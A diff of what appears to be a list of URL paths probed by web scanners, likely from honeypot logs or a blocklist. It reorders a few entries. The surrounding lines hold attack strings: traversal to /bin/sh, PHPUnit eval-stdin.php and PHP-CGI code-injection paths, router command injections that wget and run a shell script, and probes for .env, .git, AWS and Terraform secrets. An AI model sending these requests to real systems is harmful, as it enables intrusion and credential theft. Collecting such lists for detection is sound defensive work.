@@ -300,6 +300,7 @@ actuator/env
 api.ipinfo.io:443
 cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh
 cgi-bin/login.cgi
+files/
 icanhazip.com:443
 vendor/phpunit/phpunit/Util/PHP/eval-stdin.php
 HNAP1
@@ -307,7 +308,6 @@ admin/.git/config
 config/database.yml
 database/.env
 docker/.env
-files/
 server/.git/config
 ws
 .docker/.env
@@ -326,20 +326,20 @@ dqgqoeCXckuwPtxov
 index.php_%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
 laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 lib/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+pub/
 yii/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .env.sandbox
 .git/index
 .travis.yml
+api/
 config/master.key
 configuration/.env
-pub/
 settings.php
 sftp-config.json
 .env.txt
 .git/logs/HEAD
 _%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
-api/
 hello.world_%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 index.php_-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input
 test.hello_%25ADd+allow_url_include%3D1+%25ADd+auto_prepend_file%3Dphp://input
@@ -347,6 +347,7 @@ vendor/phpunit/Util/PHP/eval-stdin.php
 vendor/phpunit/phpunit/LICENSE/eval-stdin.php
 vendor/phpunit/src/Util/PHP/eval-stdin.php
 www.zip
+Bin/ScreenConnect.ClientSetup.msi_e=Access_y=Guest
 V2/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 admin/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 api/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
@@ -381,19 +382,18 @@ ws/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 www/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 aab9
 conf/.env
+downloads/
 ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application
 src/.git/config
 static../.git/config
 wp-config.php.orig
 .env.1
 .well-known/pki-validation/update
-Bin/ScreenConnect.ClientSetup.msi_e=Access_y=Guest
 app/.env.local
 assets../.git/config
 autodiscover/autodiscover.json_@zdi/Powershell
 config.py
 config/aws.json
-downloads/
 media../.git/config
 public_html/.env
 wp-config.bak
@@ -435,6 +435,7 @@ api/.env.local
 backend/.env.local
 dana-na/auth/url_default/welcome.cgi
 deploy/.env
+openapi.json
 shared/.env
 terraform.tfstate.backup
 .env.yml
@@ -443,7 +444,6 @@ abc6
 abc8
 docker-compose.override.yml
 manager/html
-openapi.json
 register
 vendor/.env
 .env.copy
@@ -1998,6 +1998,7 @@ phpmy-admin/index.php_lang=en
 phpmy/index.php_lang=en
 phpmyAdmin/index.php_lang=en
 phpmyadmin
+phpmyadmin/
 phpmyadmin/index.php_lang=en
 phpmyadmin1/index.php_lang=en
 phpmyadmin2/index.php_lang=en
@@ -3399,6 +3400,7 @@ cgi-bin/awstats/awstats.pl
 cgi-bin/cloud_update.cgi
 cgi-bin/config.exp
 cgi-bin/downloadFlile.cgi_payload=_cd__IFS_/tmp_rm__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_totolink.download__
+cgi-bin/home.tcl
 cgi-bin/kerbynet_Action=x509view_Section=NoAuthREQ_User=_x509type=__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_zeroshell___
 cgi-bin/luci/
 cgi-bin/luci/_stok=/api/xqsystem/init_info
@@ -4398,7 +4400,6 @@ phpinfo.old
 phpinfo1.php
 phpinfo2.php
 phpmyadmin.php
-phpmyadmin/
 phpmyadmin/.env
 phpmyadmin/phpinfo.php
 phpspec.yml
@@ -4699,6 +4700,7 @@ site/.env.save
 site/auth.json
 site_cg/application/configs/application.ini
 site_cg/routes/configs/routes.ini
+sitecore/login
 sitemanager.xml
 sites/auth.json
 sites/default/.env
@@ -5025,6 +5027,7 @@ webapi/query.cgi_api=SYNO.API.Info_version=1_method=query_query=SYNO.BEE.AdminCe
 webapp/server/tests/test.env
 webclient
 webjars/swagger-ui/index.html
+weblogin.cgi
 webmail/.env
 webmail/logs/errors.log
 webmail/logs/sendmail.log
@@ -6102,7 +6105,6 @@ cert.pem_v=18e6211c771c1705
 cert.zip
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
-cgi-bin/home.tcl
 cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=aWQ=
 cgi-bin/network_tools
 cgi-bin/userLogin
@@ -7134,7 +7136,6 @@ site/env
 site/wp-includes/wlwmanifest.xml
 site_2025.zip
 site_2026.zip
-sitecore/login
 sites/%252eenv
 sites/%2eenv_v=PtoZJ
 sites/default/%2eenv_v=FfIl1
@@ -7385,7 +7386,6 @@ web/wp-includes/wlwmanifest.xml
 web_2024.zip
 webapp/.env
 webclient/
-weblogin.cgi
 webpack.config.js_v=18e6211f8eca67f6
 website/.env_v=18e62111a9652313
 website/wp-includes/wlwmanifest.xml
